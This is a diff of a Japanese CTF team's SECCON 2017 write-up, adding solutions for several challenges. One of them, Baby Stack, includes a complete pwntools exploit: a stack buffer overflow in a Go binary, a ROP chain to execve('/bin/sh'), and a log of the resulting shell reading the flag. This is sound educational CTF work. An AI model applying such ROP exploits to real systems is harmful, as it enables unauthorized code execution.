@@ -3,7 +3,7 @@
 - 参加者: iasakura, m0riiiii, taretanian, +1
 - 得点: 1700pt, 順位: 93rd (日本 30th)
 
-## Vigenere3d (Crypto, 100pt)
+## Vigenere3d (Crypto, 100pt, @m0riiiii)
 
 > Vigenere3d
 > ----- Vigenere3d.py
@@ -122,7 +122,7 @@ print('flag: %s' % ''.join([s[m.evaluate(c).as_long()] for c in flag]))
 
 flag: SECCON{Welc0me_to_SECCON_CTF_2017}
 
-## SHA-1 is dead (Crypto, 100pt)
+## SHA-1 is dead (Crypto, 100pt, @m0riiiii)
 > SHA-1 is dead
 > http://sha1.pwn.seccon.jp/
 > Upload two files satisfy following conditions:
@@ -142,7 +142,7 @@ Googleの衝突pdf(shattered-1.pdf, shattered-2.pdf)を取得し、
 それぞれの後ろに同じ値を2017KiB < size < 2018KiBとなるように書き込んで
 送信すれば終了。
 
-## Ps and Qs (Crypto, 200pt)
+## Ps and Qs (Crypto, 200pt, @m0riiiii, @iasakura)
 
 > Ps and Qs
 > Decrypt it.
@@ -208,3 +208,485 @@ openssl rsautl -decrypt -inkey key.pem -in cipher
 
 無事、flagを取得できた。
 SECCON{1234567890ABCDEF}
+
+## putchar music (Programming, 100pt, @iasakura)
+
+> This one line of C program works on Linux Desktop. What is this movie's title?
+> Please answer the flag as SECCON{MOVIES_TITLE}, replace all alphabets with capital letters, and spaces with underscores.
+```
+main(t,i,j){unsigned char p[]="###<f_YM\204g_YM\204g_Y_H #<f_YM\204g_YM\204g_Y_H #+-?[WKAMYJ/7 #+-?[WKgH #+-?[WKAMYJ/7hk\206\203tk\\YJAfkkk";for(i=0;t=1;i=(i+1)%(sizeof(p)-1)){double x=pow(1.05946309435931,p[i]/6+13);for(j=1+p[i]%6;t++%(8192/j);)putchar(t>>5|(int)(t*x));}}
+```
+
+何も考えずに `SECCON{STAR_WARS}` って入れたら終わった。
+
+## JPEG file (Binary, 100pt, @iasakura)
+
+> Read this JPEG is broken.
+> It will be fixed if you change somewhere by 1 bit.
+> tktk-892009a0993d079214efa167cda2e7afc85e6b9cb38588cba9dab23eb6eb3d46 
+
+1bit だけ反転した JPEG file が与えられるので復元する問題。復元できたか
+どうかの確認は PIL で読み込めるかどうかで正しく復元できたかが分かるの
+で、すべてのビットについて1bit反転を試せばいいだけ。
+
+```solve.py
+from PIL import Image
+import os
+import sys
+
+data = None
+with open('img.jpg') as f:
+    data = f.read()
+for i in range(len(data)):
+    for j in range(8):
+        mask = 1 << j
+        try_ans = [c for c in data]
+        try_ans[i] = chr(ord(data[i]) ^ mask)
+        try:
+            os.system('rm img_ans.jpg')
+            with open('img_ans.jpg', 'a') as f:
+                f.write(''.join(try_ans))
+            im = Image.open("img_ans.jpg")
+            width, height = im.size
+            for h in range(height):
+                for w in range(width):
+                    print(im.getpixel((w, h)))
+            sys.exit(0l)
+        except IOError:
+            pass
+```
+
+## Baby Stack (Pwn, 100pt, @iasakura)
+
+> Can you do a traditional stack attack?
+
+> Host : baby_stack.pwn.seccon.jp
+> Port : 15285
+> baby_stack-7b078c99bb96de6e5efc2b3da485a9ae8a66fd702b7139baf072ec32175076d8 
+
+### 事前調査
+
+名前とメッセージを入力するとそれを表示するだけのバイナリ。
+
+```
+`--> ./baby_stack
+Please tell me your name >> AAAA
+Give me your message >> BBBB
+Thank you, AAAA!
+msg : BBBB
+```
+
+静的リンクされているので、RELRO は無し。
+
+```
+`--> file baby_stack
+baby_stack: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), statically linked, not stripped
+`--> checksec -f baby_stack
+RELRO           STACK CANARY      NX            PIE
+No RELRO        No canary found   NX enabled    No PIE
+```
+
+関数の命名規則 (パッケージ名小文字、関数名大文字) から Go のバイナリかなと推測できた。
+
+### 解析
+
+`main` が Go ランタイム内の関数なので、ユーザープログラムのエントリポイントを見つける必要がある。
+gdb で起動して入力待ちの時点で`C-c` して実行を止め、`bt` (backtrace) コマンドでスタックフレームを
+覗くとどうやら `main.main` がエントリポイントらしいのでそこから読んでいく。
+
+がサイズが大きくていまいち処理が追えない…。方針を変えて、試しに大量の文字列を入れてみると
+Go の例外で実行が異常終了することに気づいた。
+
+```
+`--> ./baby_stack
+Please tell me your name >> A
+Give me your message >> AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+runtime: out of memory: cannot allocate 4702111234475032576-byte block (1048576 in use)
+fatal error: out of memory
+
+runtime stack:
+runtime.throw(0x50c400, 0xd)
+        /usr/lib/go-1.6/src/runtime/panic.go:547 +0x90
+runtime.largeAlloc(0x4141414141414141, 0x7efd00000003, 0xc800000013)
+        /usr/lib/go-1.6/src/runtime/malloc.go:768 +0xdd
+runtime.mallocgc.func3()
+        /usr/lib/go-1.6/src/runtime/malloc.go:664 +0x33
+runtime.systemstack(0x5a0300)
+        /usr/lib/go-1.6/src/runtime/asm_amd64.s:291 +0x79
+runtime.mstart()
+        /usr/lib/go-1.6/src/runtime/proc.go:1051
+
+goroutine 1 [running]:
+runtime.systemstack_switch()
+        /usr/lib/go-1.6/src/runtime/asm_amd64.s:245 fp=0xc82003fb60 sp=0xc82003fb58
+runtime.mallocgc(0x4141414141414141, 0x0, 0xc800000003, 0xc820076000)
+        /usr/lib/go-1.6/src/runtime/malloc.go:665 +0x9eb fp=0xc82003fc38 sp=0xc82003fb60
+runtime.rawstring(0x4141414141414141, 0x0, 0x0, 0x0, 0x0, 0x0)
+        /usr/lib/go-1.6/src/runtime/string.go:284 +0x70 fp=0xc82003fc80 sp=0xc82003fc38
+runtime.rawstringtmp(0x0, 0x4141414141414141, 0x0, 0x0, 0x0, 0x0, 0x0)
+        /usr/lib/go-1.6/src/runtime/string.go:111 +0xb7 fp=0xc82003fcb8 sp=0xc82003fc80
+runtime.slicebytetostring(0x0, 0x4141414141414141, 0x4141414141414141, 0x4141414141414141, 0x0, 0x0)
+        /usr/lib/go-1.6/src/runtime/string.go:93 +0x6f fp=0xc82003fd50 sp=0xc82003fcb8
+main.main()
+        /home/yutaro/CTF/SECCON/2017/baby_stack/baby_stack.go:23 +0x2f8 fp=0xc82003ff50 sp=0xc82003fd50
+runtime.main()
+        /usr/lib/go-1.6/src/runtime/proc.go:188 +0x2b0 fp=0xc82003ffa0 sp=0xc82003ff50
+runtime.goexit()
+        /usr/lib/go-1.6/src/runtime/asm_amd64.s:1998 +0x1 fp=0xc82003ffa8 sp=0xc82003ffa0
+```
+
+スタックトレースを見るとバッファオーバーフローしているっぽいので落ちたところから逆向きに読んでいくと、
+入力メッセージを_長さだけ_スタックにコピーしている部分をみつけた (`main.memcpy`)。どう見てもここがバッファオーバーフローの原因だ。
+
+スタックバッファオーバーフローなんでスタック中のリターンポインタを書き換えて ROP に持ち込むだけかと
+思ったら、オーバーフローでスタック上のポインタを書き換えると `ret` にたどり着く前に Go の例外でプログラムが終了してしまう。想定解法はアクセス可能なアドレスでその部分を埋めて異常終了を避けることらしいが、試しに0で
+埋めてみるとなぜか `ret` まで実行できた。
+
+`ret` に辿りつけたらあとは適当に ROP をする。`execve("/bin/sh", NULL, NULL)` が呼び出せたらシェルが起動できるのでそれを目標にする。libc の `execve` 関数はバイナリ内に無いので、システムコールで呼び出すことを考えると、
+```
+$rax = sys_execve (59)
+$rdi = address of "/bin/sh\x00"
+$rsi = NULL
+$rdx = NULL
+```
+を入れて`syscall` 命令を実行すればいい。(x86\_64 のシステムコール表は http://blog.rchapman.org/posts/Linux_System_Call_Table_for_x86_64/ を参考にした。)
+
+`"/bin/sh"` はバイナリ内にないので自分で作る必要がある。まず `read` を読んで固定アドレスに`"/bin/sh"`
+を読みこませる手もあるらしいが、たまたま異常終了した時の`$rdi` が `$rsp` の少し上を指していたので、
+`add rdi, 0x10` を繰り返して `rdi` をスタックに置いた`"/bin/sh"` のアドレスに持っていくことにした。
+他のレジスタは`pop` で普通に読みこませれば OK.
+
+エクスプロイトコード
+```
+from pwn import *
+
+binary = 'baby_stack'
+addr = 'baby_stack.pwn.seccon.jp'
+port = 15285
+
+context.log_level = 'DEBUG'
+context.terminal=['tmux', 'splitw', '-h']
+
+env = {'LD_LIBRARY_PATH' : '.'}
+
+if 'REMOTE' in os.environ:
+    p = remote(addr, port)
+else:
+    p = process(binary, env = env)
+
+if 'DEBUG' in os.environ:
+    gdb.attach(p)
+
+# Exploit code
+
+# 0x0045621c: add rdi, 0x10 ; ret  ;  (1 found)
+add_rdi_0x10 = 0x0045621c
+# 0x0046defd: pop rsi ; ret  ;  (1 found)
+pop_rsi = 0x0046defd
+# 0x00448145: pop rdx ; setbe byte [rsp+0x50] ; add rsp, 0x38 ; ret  ;  (1 found)
+pop_rdx = 0x00448145
+# 0x004969fa: pop rax ; ret  ;  (1 found)
+pop_rax = 0x004969fa
+# 0x00456889: syscall  ; ret  ;  (1 found)
+syscall = 0x00456889
+# ret
+ret = 0x101465
+
+payload = ''
+payload += p64(ret)
+payload += p64(pop_rsi)
+payload += '/bin/sh\x00'
+payload += p64(add_rdi_0x10) * (49 + 1)
+payload += p64(pop_rsi) + p64(0)
+payload += p64(pop_rax) + p64(59)
+payload += p64(pop_rdx) + p64(0)
+payload += p64(0) * 7
+payload += p64(syscall)
+
+
+p.sendlineafter('>> ', 'A' * 1)
+p.sendlineafter('>> ', '\x00' * 0x198 + payload)
+
+p.interactive()
+```
+
+実行するとこんな感じになる。
+
+```
+`--> REMOTE= python solve.py 
+[+] Opening connection to baby_stack.pwn.seccon.jp on port 15285: Done
+[DEBUG] Received 0x1c bytes:
+    'Please tell me your name >> '
+[DEBUG] Sent 0x2 bytes:
+    'A\n'
+[DEBUG] Received 0x18 bytes:
+    'Give me your message >> '
+[DEBUG] Sent 0x3b1 bytes:
+    00000000  00 00 00 00  00 00 00 00  00 00 00 00  00 00 00 00  │····│····│····│····│
+    *
+    00000190  00 00 00 00  00 00 00 00  65 14 40 00  00 00 00 00  │····│····│e·@·│····│
+    000001a0  fd de 46 00  00 00 00 00  2f 62 69 6e  2f 73 68 00  │··F·│····│/bin│/sh·│
+    000001b0  1c 62 45 00  00 00 00 00  1c 62 45 00  00 00 00 00  │·bE·│····│·bE·│····│
+    *
+    00000340  fd de 46 00  00 00 00 00  00 00 00 00  00 00 00 00  │··F·│····│····│····│
+    00000350  fa 69 49 00  00 00 00 00  3b 00 00 00  00 00 00 00  │·iI·│····│;···│····│
+    00000360  45 81 44 00  00 00 00 00  00 00 00 00  00 00 00 00  │E·D·│····│····│····│
+    00000370  00 00 00 00  00 00 00 00  00 00 00 00  00 00 00 00  │····│····│····│····│
+    *
+    000003a0  00 00 00 00  00 00 00 00  89 68 45 00  00 00 00 00  │····│····│·hE·│····│
+    000003b0  0a                                                  │·│
+    000003b1
+[*] Switching to interactive mode
+[DEBUG] Received 0x14 bytes:
+    'Thank you, !\n'
+    'msg : \n'
+Thank you, !
+msg : 
+$ ls
+[DEBUG] Sent 0x3 bytes:
+    'ls\n'
+[DEBUG] Received 0x14 bytes:
+    'baby_stack\n'
+    'flag.txt\n'
+baby_stack
+flag.txt
+$ cat flag.txt
+[DEBUG] Sent 0xd bytes:
+    'cat flag.txt\n'
+[DEBUG] Received 0x30 bytes:
+    "SECCON{'un54f3'm0dul3_15_fr13ndly_70_4774ck3r5}\n"
+SECCON{'un54f3'm0dul3_15_fr13ndly_70_4774ck3r5}
+```
+
+## Powerful_Shell (Binary, 300pt, @iasakura)
+
+> Crack me.
+> powerful_shell.ps1-1fb3af91eafdbebf3b3efa3b84fcc10cfca21ab53db15c98797b500c739b0024 
+
+忘れた…。適当にやるだけ。
+
+## Qubic Rube (Programming, 300pt, @iasakura, )
+
+> Please continue to solve Rubic's Cube and read QR code.
+> http://qubicrube.pwn.seccon.jp:33654/
+
+URLにアクセスするとQRコードが貼り付けられた立方体が回ってるアニメが流れる。
+
+![](./img/seccon2017/qr1.png)
+
+どれかの面が _次のステージ_ のURL をエンコードした画像になっているので、適当にスマホで撮影して
+アクセスすると…
+
+![](./img/seccon2017/qr2.png)
+
+ルービックキューブの容量で画像が組み換えられていくんだなと推測できる。キューブの回転のアニメーションは
+JavaScript で実装されていて、ソース内に各面の画像の URL が埋め込んである。
+ハズレの面をデコードすると1/50とか2/50とかでるので、50回QRデコードすれば終わるらしい。
+この時点で自動化を考え始める。方針は以下の通り
+
+1. 各面の画像の URL を正規表現を使って取得する。
+2. 各面を 3x3 の小画像 (ピース) に分割し、色ごとに分けておく。
+3. 各ピース画像を、(i) 角に位置するピース (ii) 中央に位置するピース (iii) それ以外
+   分類する。これは黒画素が含まれる辺の本数を数えればできる。
+4. ピースを結合することdえ画像を復元する。(i), (ii) は それぞれ 4! 通り、(iii) は回転を考えると4
+   通りあるので 4! * 4! * 4 = 2304 通りためす。
+5. それぞれについて QR デコード可能なもののうち URL が見つかったらアクセスして1から繰り返す
+
+実装は以下のとおり。
+
+```
+import re
+import urllib
+import urllib.request
+from pyzbar.pyzbar import decode
+from PIL import Image
+import io
+from itertools import permutations, product
+
+def check_color(img):
+    max_width  = img.width
+    max_height = img.height
+    
+    for h in range(max_height):
+        for w in range(max_width):
+            color = img.getpixel((w,h))
+            if color != (0,0,0):
+                return color
+
+def check_line(img, w1, w2, h1, h2):
+    if w1 == w2:
+        for h in range(h2):
+            pix = img.getpixel((w1,h))
+            if pix == (0,0,0):
+                return True
+    if h1 == h2:
+        for w in range(w2):
+            pix = img.getpixel((w,h1))
+            if pix == (0,0,0):
+                return True
+    return False
+            
+def check_pos(img):
+    has_black_u = check_line(img, 0, img.width, 0, 0)
+    has_black_l = check_line(img, 0, 0, 0, img.height)
+    has_black_r = check_line(img, img.width-1, img.width-1, 0, img.height)
+    has_black_d = check_line(img, 0, img.width, img.height-1, img.height-1)
+
+    if not has_black_u:
+        if not has_black_l:
+            return 0
+        elif not has_black_r:
+            return 2
+        else:
+            return 1
+    if not has_black_l:
+        if not has_black_d:
+            return 6
+        else:
+            return 3
+    if not has_black_r:
+        if not has_black_d:
+            return 8
+        else:
+            return 5
+    if not has_black_d:
+        return 7
+    return 4
+
+def concat_imgs(imgs, width, height):
+    canvas = Image.new("RGB",(width, height),(255, 255, 255))
+    
+    for i in range(3):
+        for j in range(3):
+            canvas.paste(imgs[i][j], (i * (width // 3), j * (height // 3)))
+
+    return canvas
+
+def normalize_img(img, pos):
+    if pos == 0 or pos == 1 or pos == 4:
+        return img
+    if pos == 2 or pos == 5:
+        return img.transpose(Image.ROTATE_90)
+    if pos == 3 or pos == 6:
+        return img.transpose(Image.ROTATE_270)
+    if pos == 7 or pos == 8:
+        return img.transpose(Image.ROTATE_180)
+
+def rotate_img(img, pos):
+    if pos == (0, 0) or pos == (0, 1) or pos == (1, 1):
+        return img
+    if pos == (0, 2) or pos == (1, 2):
+        return img.transpose(Image.ROTATE_270)
+    if pos == (1, 0) or pos == (2, 0):
+        return img.transpose(Image.ROTATE_90)
+    if pos == (2, 1) or pos == (2, 2):
+        return img.transpose(Image.ROTATE_180)
+
+    
+def enumerate_img(imgs):
+    # print(imgs)
+    corner_poss = [(0, 0), (0, 2), (2, 0), (2, 2)]
+    side_poss = [(1, 0), (0, 1), (1, 2), (2, 1)]
+    corner_imgs = []
+    side_imgs = []
+    for poss in permutations(corner_poss):
+        corner_imgs.append([(pos, rotate_img(img, pos)) for (img, pos) in zip(imgs['corner'], poss)])
+
+    for poss in permutations(side_poss):
+        side_imgs.append([(pos, rotate_img(img, pos)) for (img, pos) in zip(imgs['side'], poss)])
+
+    center_imgs = [[((1, 1), rotate_img(imgs['center'][0], pos))] for pos in [(0, 0), (0, 2), (2, 0), (2, 2)]]
+
+    for side_img, corner_mig, center_imgs in product(side_imgs, corner_imgs, center_imgs):
+        imgs = [[None for j in range(3)] for i in range(3)]
+        for pos, img in side_img + corner_mig + center_imgs:
+            # rotate_img(img, pos).show()
+            # input('pos = %s\nOK?' % str(pos))
+            imgs[pos[1]][pos[0]] = img
+        yield imgs
+
+def is_next_url(data):
+    return 'http://qubicrube.pwn.seccon.jp' in data
+        
+def QRdecode(img):
+    decode_data = decode(img)
+    if len(decode_data) == 0:
+        return None
+    else:
+        data = decode_data[0].data.decode('utf-8')
+        print(data)
+        return data
+        
+def restore_img(imgs):
+    width = imgs['center'][0].width * 3
+    height = imgs['center'][0].height * 3
+
+    for cand in enumerate_img(imgs):
+        yield concat_imgs(cand, width, height)
+
+base_url = 'http://qubicrube.pwn.seccon.jp:33654'
+next_url = base_url
+has_next = True
+
+while has_next:
+    has_next = False
+    req = urllib.request.Request(next_url)
+    with urllib.request.urlopen(req) as response:
+        html = response.read().decode('utf-8')
+
+    pattern    = r"var texture.* = new loader.load\( \"(.*)\" \);"
+    match_list = re.findall(pattern, html)
+    img_list = []
+    for l in match_list:
+        print(l)
+        img_req = urllib.request.Request(base_url + l)
+        with urllib.request.urlopen(img_req) as response:
+            img = response.read()
+        img_list.append(img)
+        
+    bad_img_list = []
+    for img_data in img_list:
+        img = Image.open(io.BytesIO(img_data))
+        qrcode_data = QRdecode(img)
+        if qrcode_data is None:
+            split_img_list = []
+            split_size = img.width // 3
+            for height in range(3):
+                for width in range(3):
+                    split_img_list.append(img.crop((width*split_size, height*split_size, (width+1)*split_size, (height+1)*split_size)))
+            bad_img_list.append(split_img_list)
+            continue
+        if is_next_url(qrcode_data):
+            has_next = True
+            next_url = qrcode_data
+    
+    img_dict = dict()
+    for split_img_list in bad_img_list:
+        for split_img in split_img_list:
+            color = check_color(split_img)
+            pos = check_pos(split_img)
+            print('%s %d' % (color, pos))
+            pos_key = ('corner' if pos in [0, 2, 6, 8]
+                       else 'side' if pos in [1, 3, 5, 7]
+                       else 'center')
+            if color not in img_dict:
+                img_dict[color] = {'side': [], 'corner': [], 'center': []}
+            # normalize_img(split_img, pos).show()
+            # input('pos is %s\n' % str(pos))
+            img_dict[color][pos_key].append(normalize_img(split_img, pos))
+
+    for color, imgs in img_dict.items():
+        for img in restore_img(imgs):
+            data = QRdecode(img)
+            # img.show()
+            # input('OK?')
+            if data is None:
+                continue
+            if is_next_url(data):
+                has_next = True
+                next_url = data
+            break
+            
+```
+
+回線が速ければ大体5分位で終わるはず。
